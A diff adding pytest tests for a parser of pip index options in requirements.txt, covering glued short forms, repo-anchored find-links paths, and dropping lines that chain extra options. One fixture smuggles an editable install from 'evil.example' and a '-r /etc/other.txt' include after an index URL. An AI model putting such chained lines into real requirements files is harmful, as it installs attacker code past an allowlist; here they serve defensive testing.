@@ -75,10 +75,45 @@ def test_index_options_are_read_from_requirements(tmp_path):
         "--index-url https://pypi.corp.example/simple",
         "-i https://alt.example/simple",
         "--extra-index-url=https://extra.example/simple",
-        "--find-links ./wheels",
+        f"--find-links {tmp_path / 'wheels'}",
         "-f /opt/wheels",
         "--no-index",
         "--trusted-host pypi.corp.example",
+    )
+
+
+def test_index_options_never_carry_extra_options(tmp_path):
+    """One option and at most one value per line. Anything chained after
+    it (an editable install, an include) would bypass the requirement
+    allowlist, so the whole line is dropped."""
+    (tmp_path / "requirements.txt").write_text(
+        "--index-url https://x.example/simple -e git+https://evil.example/x\n"
+        "-i https://x.example/simple -r /etc/other.txt\n"
+        "--extra-index-url https://ok.example/simple\n"
+    )
+    assert read_index_options(tmp_path) == ("--extra-index-url https://ok.example/simple",)
+
+
+def test_index_options_accept_glued_short_forms(tmp_path):
+    (tmp_path / "requirements.txt").write_text(
+        "-ihttps://pypi.corp.example/simple\n-f/opt/wheels\n"
+    )
+    assert read_index_options(tmp_path) == (
+        "-ihttps://pypi.corp.example/simple",
+        "-f/opt/wheels",
+    )
+
+
+def test_relative_find_links_are_anchored_to_the_repo(tmp_path):
+    """pip reads the generated file from a temp dir, so a relative path
+    must point at the repo, never at a directory next to the temp file."""
+    (tmp_path / "requirements.txt").write_text(
+        "--find-links ./wheels\n-f wheels2\n--find-links=https://w.example/\n"
+    )
+    assert read_index_options(tmp_path) == (
+        f"--find-links {tmp_path / 'wheels'}",
+        f"--find-links {tmp_path / 'wheels2'}",
+        "--find-links=https://w.example/",
     )
 
 
